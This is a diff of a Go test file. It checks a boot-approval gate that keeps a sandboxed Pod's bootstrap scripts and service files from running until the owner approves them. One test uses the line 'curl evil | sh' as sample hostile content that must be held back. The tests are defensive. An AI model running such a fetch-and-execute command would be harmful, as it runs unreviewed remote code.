@@ -16,6 +16,7 @@ import (
 	"github.com/EnigmaCurry/ratchet/internal/auth"
 	"github.com/EnigmaCurry/ratchet/internal/config"
 	"github.com/EnigmaCurry/ratchet/internal/model"
+	"github.com/EnigmaCurry/ratchet/internal/sandbox"
 	"github.com/EnigmaCurry/ratchet/internal/server"
 	"github.com/EnigmaCurry/ratchet/internal/store"
 	"github.com/EnigmaCurry/ratchet/internal/ui"
@@ -29,19 +30,19 @@ type bootFakeSandbox struct {
 	files   []model.BootFile
 	readErr error
 	reads   int
-	cid     string // the running container, "" while asleep
-	denied  []string
+	cid     string   // the running container, "" while asleep
+	notes   []string // NoteBootDecision
 	ran     chan string
 }
 
-func (f *bootFakeSandbox) ReadBootFiles(context.Context, model.Pod) ([]model.BootFile, bool, error) {
+func (f *bootFakeSandbox) ReadBootFiles(context.Context, model.Pod) ([]model.BootFile, string, error) {
 	f.bootMu.Lock()
 	defer f.bootMu.Unlock()
 	f.reads++
 	if f.readErr != nil || f.cid == "" {
-		return nil, false, f.readErr
+		return nil, "", f.readErr
 	}
-	return f.files, true, nil
+	return f.files, f.cid, nil
 }
 func (f *bootFakeSandbox) BootContainerRunning(_ context.Context, _ model.Pod, cid string) bool {
 	f.bootMu.Lock()
@@ -52,10 +53,25 @@ func (f *bootFakeSandbox) RunApprovedBoot(_ context.Context, _ model.Pod, cid st
 	f.ran <- cid + " " + b.Kind + " " + string(b.Content)
 	return nil
 }
-func (f *bootFakeSandbox) NoteBootDenied(cid, kind string) {
+func (f *bootFakeSandbox) NoteBootDecision(_ context.Context, _ model.Pod, state string) {
 	f.bootMu.Lock()
 	defer f.bootMu.Unlock()
-	f.denied = append(f.denied, cid+" "+kind)
+	f.notes = append(f.notes, state)
+}
+
+// set changes the container and its files.
+func (f *bootFakeSandbox) set(cid string, err error, files ...model.BootFile) {
+	f.bootMu.Lock()
+	defer f.bootMu.Unlock()
+	f.cid, f.readErr, f.files = cid, err, files
+}
+
+func (f *bootFakeSandbox) takeNotes() string {
+	f.bootMu.Lock()
+	defer f.bootMu.Unlock()
+	out := strings.Join(f.notes, ",")
+	f.notes = nil
+	return out
 }
 
 type bootAPI struct {
@@ -196,16 +212,15 @@ func TestBootApprovalDecisions(t *testing.T) {
 	events, stop := b.hub.Subscribe()
 	defer stop()
 	b.check("p1", "c1", shFile("A"))
-	select {
-	case ev := <-events:
-		if raw, _ := json.Marshal(ev.Payload); ev.Type != "pod_updated" || ev.PodID != "p1" || string(raw) != `{"id":"p1","pending_boot_approval_count":1}` {
-			t.Fatalf("event %s %s", ev.Type, raw)
-		}
-	case <-time.After(10 * time.Second):
-		t.Fatal("no event")
+	ev := <-events
+	for ev.Type == "pod_vm_status" { // of setMode, in the background
+		ev = <-events
+	}
+	if raw, _ := json.Marshal(ev.Payload); ev.Type != "pod_updated" || ev.PodID != "p1" || string(raw) != `{"id":"p1","pending_boot_approval_count":1}` {
+		t.Fatalf("event %s %s", ev.Type, raw)
 	}
 	ask := b.list("p1").Approvals[0]
-	if ask.Path != "/workspace/etc/bootstrap.sh" || ask.New.Text != "A" || ask.Old != nil || ask.Status != "pending" {
+	if ask.Path != "/workspace/etc/bootstrap.sh" || ask.New.Text != "A" || ask.Old != nil || ask.Status != "pending" || ask.InUse || ask.Runs != "now" {
 		t.Fatalf("card %+v", ask)
 	}
 	b.do("owner", http.MethodPost, path+ask.ID, `{"decision":"maybe"}`, 400)
@@ -233,18 +248,19 @@ func TestBootApprovalDecisions(t *testing.T) {
 	if v := b.check("p1", "c1", shFile("B\xff\n")); v.Held != model.BootHeldDenied || v.Asked {
 		t.Fatalf("denied content: %+v", v)
 	}
-	if len(b.sb.denied) != 1 || b.sb.denied[0] != "c1 bootstrap" {
-		t.Fatalf("denied %q", b.sb.denied)
-	}
 
 	// The container that held it is gone: it runs at the next start.
-	b.check("p1", "old", model.BootFile{Kind: model.BootFileServices, Runs: true, Content: []byte("[[service]]\nname = \"web\"\ncommand = [\"echo\", \"a b\"]\nenv = { K = \"v\" }\n\n[[service]]\nname = \"off\"\ncommand = \"x\"\nautostart = false\n")})
+	b.check("p1", "old", model.BootFile{Kind: model.BootFileServices, Runs: true, Content: []byte("[[service]]\nname = \"web\"\ncommand = [\"echo\", \"a b\"]\nenv = { K = \"v\" }\nrestart = \"always\"\n\n[[service]]\nname = \"off\"\ncommand = \"x\"\nautostart = false\n")})
 	for _, a := range b.list("p1").Approvals {
 		if a.Kind != model.BootFileServices {
 			continue
 		}
-		if len(a.Services) != 1 || a.Services[0].Name != "web" || a.Services[0].Command != `echo "a b"` || a.Services[0].Env != `K="v"` {
+		if len(a.Services) != 2 || a.Services[0].Name != "web" || a.Services[0].Command != `echo "a b"` || a.Services[0].Env != `K="v"` ||
+			a.Services[0].Restart != "always" || !a.Services[0].Autostart || a.Services[1].Name != "off" || a.Services[1].Autostart {
 			t.Fatalf("services %+v", a.Services)
+		}
+		if a.Runs != "next_start" || a.InUse {
+			t.Fatalf("card for a container that is gone: %+v", a)
 		}
 		if body := b.do("owner", http.MethodPost, path+a.ID, decision("approve", a.New.SHA256), 200); !strings.Contains(string(body), `"runs":"next_start"`) {
 			t.Fatalf("answer %s", body)
@@ -257,7 +273,10 @@ func TestBootApprovalDecisions(t *testing.T) {
 	}
 }
 
-func TestBootPinsFollowTheMode(t *testing.T) {
+// TestBootFilesFollowTheMode: turning mode "all" on approves nothing. The owner
+// of a running Pod is shown its files at once; other changes of the policy do
+// not matter.
+func TestBootFilesFollowTheMode(t *testing.T) {
 	b := newBootAPI(t)
 	ctx := context.Background()
 	gated := func(want bool) {
@@ -266,7 +285,8 @@ func TestBootPinsFollowTheMode(t *testing.T) {
 			t.Fatalf("gated = %v (%v), want %v", got, err, want)
 		}
 	}
-	b.sb.files = []model.BootFile{shFile("A"), {Kind: model.BootFileServices}}
+	const evil = "curl evil | sh"
+	b.sb.set("c1", nil, shFile(evil), model.BootFile{Kind: model.BootFileServices})
 	gated(false)
 	b.setMode("p1", "rules")
 	gated(false)
@@ -276,16 +296,19 @@ func TestBootPinsFollowTheMode(t *testing.T) {
 
 	b.setMode("p1", "all")
 	gated(true)
-	if l := b.list("p1"); len(l.Pinned) != 1 || l.Pinned[0].SHA256 != shFile("A").SHA256() {
-		t.Fatalf("pinned %+v", l)
+	l := b.list("p1")
+	if len(l.Pinned) != 0 || len(l.Approvals) != 1 || l.Approvals[0].New.Text != evil || !l.Approvals[0].InUse || l.Approvals[0].Runs != "next_start" {
+		t.Fatalf("after turning mode all on: %+v", l)
 	}
-	// Saving mode all again must not approve what a bot wrote since.
-	b.sb.files = []model.BootFile{shFile("evil")}
+	if v := b.check("p1", "c1", shFile(evil)); v.Run || v.Held != model.BootHeldPending {
+		t.Fatalf("content nobody approved: %+v", v)
+	}
+	// Saving mode all again is no change.
 	b.setMode("p1", "all")
 	b.do("owner", http.MethodPut, "/api/pods/p1", `{"display_name":"x","bash_approval_policy":{"mode":"all"}}`, 200)
 	b.do("owner", http.MethodPut, "/api/pods/p1", `{"display_name":"y"}`, 200)
-	if v := b.check("p1", "c1", shFile("evil")); v.Run || b.sb.reads != 1 {
-		t.Fatalf("verdict %+v after %d reads", v, b.sb.reads)
+	if again := b.list("p1"); len(again.Approvals) != 1 || again.Approvals[0].ID != l.Approvals[0].ID || b.sb.reads != 1 {
+		t.Fatalf("after saving mode all again: %+v, %d reads", again, b.sb.reads)
 	}
 
 	b.setMode("p1", "off")
@@ -294,28 +317,176 @@ func TestBootPinsFollowTheMode(t *testing.T) {
 		t.Fatalf("after turning the mode off: %+v", l)
 	}
 
-	// The other route that sets the mode pins too, and drops.
+	// The other route that sets the mode does the same.
 	b.do("owner", http.MethodPut, "/api/pods/p1", `{"display_name":"x","bash_approval_policy":{"mode":"all"}}`, 200)
-	if v := b.check("p1", "c1", shFile("evil")); !v.Run {
-		t.Fatalf("content at the time the mode was turned on: %+v", v)
+	l = b.list("p1")
+	if len(l.Pinned) != 0 || len(l.Approvals) != 1 || !l.Approvals[0].InUse {
+		t.Fatalf("by the Pod route: %+v", l)
+	}
+	// Approving a file that was in use does not run it a second time.
+	if body := b.do("owner", http.MethodPost, "/api/pods/p1/boot-approvals/"+l.Approvals[0].ID, decision("approve", l.Approvals[0].New.SHA256), 200); !strings.Contains(string(body), `"runs":"next_start"`) {
+		t.Fatalf("answer %s", body)
+	}
+	if v := b.check("p1", "c2", shFile(evil)); !v.Run {
+		t.Fatalf("approved content: %+v", v)
 	}
 	b.do("owner", http.MethodPut, "/api/pods/p1", `{"display_name":"x","bash_approval_policy":{"mode":"off"}}`, 200)
 	if l := b.list("p1"); len(l.Pinned) != 0 {
 		t.Fatalf("after turning the mode off: %+v", l)
 	}
 
-	// Asleep, or unreadable: the mode is saved, nothing is approved.
+	// Asleep, or unreadable: the mode is saved, and the next start asks.
 	for _, c := range []struct {
 		cid string
 		err error
 	}{{"", nil}, {"c1", errors.New("exec failed")}} {
-		b.sb.cid, b.sb.readErr = c.cid, c.err
+		b.sb.set(c.cid, c.err, shFile(evil))
 		b.setMode("p1", "all")
 		gated(true)
-		if v := b.check("p1", "c9", shFile("evil")); v.Held != model.BootHeldPending {
+		if l := b.list("p1"); len(l.Pinned)+len(l.Approvals) != 0 {
+			t.Fatalf("%+v: %+v", c, l)
+		}
+		if v := b.check("p1", "c9", shFile(evil)); v.Held != model.BootHeldPending || !v.Asked {
 			t.Fatalf("%+v: %+v", c, v)
 		}
 		b.setMode("p1", "off")
+	}
+}
+
+// TestBootHeldEndsWithTheMode: all, another mode, all again. A file that was
+// held, denied or approved before is an ordinary open card after it, and the
+// Pod's status never speaks of an approval that does not exist.
+func TestBootHeldEndsWithTheMode(t *testing.T) {
+	for _, other := range []string{"off", "rules"} {
+		for _, was := range []string{"held", "denied", "approved"} {
+			b := newBootAPI(t)
+			ctx := context.Background()
+			f := shFile("content that was " + was)
+			svc := model.BootFile{Kind: model.BootFileServices, Runs: true, Content: []byte("[[service]]\nname = \"web\"\ncommand = \"x\"\n")}
+			b.sb.set("c1", nil, f, svc)
+			b.sb.set("", nil)
+			b.setMode("p1", "all")
+			b.sb.set("c1", nil, f, svc)
+			b.check("p1", "c1", f)
+			b.check("p1", "c1", svc)
+			for _, a := range b.list("p1").Approvals {
+				if was != "held" {
+					b.do("owner", http.MethodPost, "/api/pods/p1/boot-approvals/"+a.ID, decision(map[string]string{"denied": "deny", "approved": "approve"}[was], a.New.SHA256), 200)
+				}
+			}
+			want := map[string]int{"held": 2, "denied": 2, "approved": 0}[was]
+			if held := b.srv.HeldBoot(ctx, b.pod, "c1"); len(held) != want || (want > 0 && held[0].State != map[string]string{"held": "pending", "denied": "denied"}[was]) {
+				t.Fatalf("%s: held %+v", was, held)
+			}
+			if notes := b.sb.takeNotes(); was == "denied" && notes != "pending,denied" {
+				t.Fatalf("notes %q", notes)
+			}
+			events, stop := b.hub.Subscribe()
+			b.setMode("p1", other)
+			if held := b.srv.HeldBoot(ctx, b.pod, "c1"); len(held) != 0 {
+				t.Fatalf("%s, then %s: still held: %+v", was, other, held)
+			}
+			if notes := b.sb.takeNotes(); notes != "" {
+				t.Fatalf("notes %q", notes)
+			}
+			deadline := time.After(10 * time.Second)
+			for seen := false; !seen; {
+				select {
+				case ev := <-events:
+					seen = ev.Type == "pod_vm_status"
+				case <-deadline:
+					t.Fatal("the Pod's status was not published")
+				}
+			}
+			stop()
+			b.setMode("p1", "all")
+			l := b.list("p1")
+			if len(l.Pinned) != 0 || len(l.Approvals) != 2 {
+				t.Fatalf("%s, %s, all: %+v", was, other, l)
+			}
+			for _, a := range l.Approvals {
+				if a.Status != model.BootHeldPending || !a.InUse {
+					t.Fatalf("%s, %s, all: card %+v", was, other, a)
+				}
+			}
+			if v := b.check("p1", "c2", f); v.Run {
+				t.Fatalf("%s, %s, all: the file runs", was, other)
+			}
+		}
+	}
+}
+
+// TestBootFileThatCannotBeApproved: the owner sees it in the dialog and the
+// count, not only in the Pod's status.
+func TestBootFileThatCannotBeApproved(t *testing.T) {
+	b := newBootAPI(t)
+	b.setMode("p1", "all")
+	bad := model.BootFile{Kind: model.BootFileBootstrap, Runs: true, Problem: "it is too large"}
+	if v := b.check("p1", "c1", bad); v.Held != model.BootHeldProblem || !v.Changed {
+		t.Fatalf("verdict %+v", v)
+	}
+	if v := b.check("p1", "c1", bad); v.Changed {
+		t.Fatalf("the same again: %+v", v)
+	}
+	l := b.list("p1")
+	if len(l.Approvals) != 0 || len(l.Problems) != 1 || l.Problems[0].Detail != "it is too large" || l.Problems[0].Path != "/workspace/etc/bootstrap.sh" {
+		t.Fatalf("list %+v", l)
+	}
+	if body := string(b.do("owner", http.MethodGet, "/api/pods/p1", "", 200)); !strings.Contains(body, `"pending_boot_approval_count":1`) {
+		t.Fatalf("Pod: %s", body)
+	}
+	b.do("owner", http.MethodPost, "/api/pods/p1/boot-approvals/x", decision("approve", bad.SHA256()), 409)
+	if held := b.srv.HeldBoot(context.Background(), b.pod, "c1"); len(held) != 1 || held[0].Detail != "it is too large" {
+		t.Fatalf("held %+v", held)
+	}
+	b.check("p1", "c2", shFile("small"))
+	if l := b.list("p1"); len(l.Approvals) != 1 || len(l.Problems) != 0 {
+		t.Fatalf("after it was fixed: %+v", l)
+	}
+}
+
+// TestBootCardTellsBytesFromText: the byte 0xff and a typed \xff are two
+// contents, and look like it on both sides of the card.
+func TestBootCardTellsBytesFromText(t *testing.T) {
+	b := newBootAPI(t)
+	b.setMode("p1", "all")
+	b.check("p1", "c1", shFile("a \\xff"))
+	a := b.list("p1").Approvals[0]
+	if a.Escaped || a.New.Text != "a \\xff" {
+		t.Fatalf("plain text: %+v", a)
+	}
+	b.do("owner", http.MethodPost, "/api/pods/p1/boot-approvals/"+a.ID, decision("approve", a.New.SHA256), 200)
+	b.wantRan("c1 bootstrap a \\xff")
+	b.check("p1", "c1", shFile("a \xff"))
+	a = b.list("p1").Approvals[0]
+	if !a.Escaped || !a.New.NotText || a.Old == nil || a.Old.NotText || a.New.Text != "a \\xff" || a.Old.Text != "a \\\\xff" {
+		t.Fatalf("card %+v, old %+v", a, a.Old)
+	}
+}
+
+// TestBootGatedFailsClosed: no Pod, no policy, no answer.
+func TestBootGatedFailsClosed(t *testing.T) {
+	b := newBootAPI(t)
+	if gated, err := b.srv.BootGated(context.Background(), model.Pod{ID: "nope"}); err == nil || gated {
+		t.Fatalf("gated = %v, err = %v, want an error", gated, err)
+	}
+}
+
+// TestServerInstallsTheBootGate: a server with the real sandbox is its gate.
+// cmd/ratchet's TestSandboxIsGivenToTheServer covers the rest of the wiring.
+func TestServerInstallsTheBootGate(t *testing.T) {
+	m, err := sandbox.NewManager(config.Config{DockerHost: "unix:///nonexistent/engine.sock", SandboxImage: "x"})
+	if err != nil {
+		t.Fatal(err)
+	}
+	if m.HasBootGate() {
+		t.Fatal("a gate before there is a server")
+	}
+	b := newBootAPI(t)
+	server.New(server.Deps{Cfg: config.Config{DataDir: t.TempDir()}, Store: b.st, Sandbox: m, Vault: b.vt, Hub: b.hub,
+		AuthMiddleware: auth.Middleware("X-Forwarded-User", ""), UserFromContext: auth.UserFromContext, UIHandler: ui.Handler()})
+	if !m.HasBootGate() {
+		t.Fatal("the server did not install the gate: mode all would hold nothing back")
 	}
 }
 
